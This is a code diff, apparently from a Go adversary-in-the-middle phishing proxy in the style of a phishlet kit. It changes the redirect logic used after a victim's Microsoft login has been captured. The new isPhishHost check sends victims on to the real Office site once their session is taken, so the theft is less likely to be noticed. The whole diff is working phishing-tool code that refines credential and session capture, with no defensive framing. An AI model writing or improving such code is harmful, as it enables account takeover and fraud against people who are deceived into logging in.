@@ -1949,7 +1949,11 @@ func (e *Engine) afterAuthExit(w http.ResponseWriter, r *http.Request, p *Phishl
 	if err != nil || target.Host == "" {
 		return false
 	}
-	if _, loop := e.reverseHost[strings.ToLower(target.Host)]; loop {
+	// Only a target that is itself a phish host would bounce the victim back
+	// into the proxy. The configured landing page is usually a real Microsoft
+	// host (www.office.com), which is also a proxy host, and blocking that
+	// left every capture inside the proxied app.
+	if e.isPhishHost(target.Host) {
 		return false
 	}
 	host := strings.ToLower(stripPort(r.Host))
@@ -1971,6 +1975,17 @@ func (e *Engine) afterAuthExit(w http.ResponseWriter, r *http.Request, p *Phishl
 	log.Printf("[RAVAGER] session complete, landing victim %s on %s", victimID, p.RedirectURL)
 	http.Redirect(w, r, p.RedirectURL, http.StatusFound)
 	return true
+}
+
+// isPhishHost reports whether host is one of the proxy's own phish hosts or a
+// subdomain of the phish domain. Redirecting a victim there would send them
+// straight back through the proxy instead of ending the visit.
+func (e *Engine) isPhishHost(host string) bool {
+	h := strings.ToLower(stripPort(host))
+	if _, ok := e.hostMap[h]; ok {
+		return true
+	}
+	return e.domain != "" && (h == e.domain || strings.HasSuffix(h, "."+e.domain))
 }
 
 // isDocumentNav is true for a top-level page load and false for fetch, XHR,
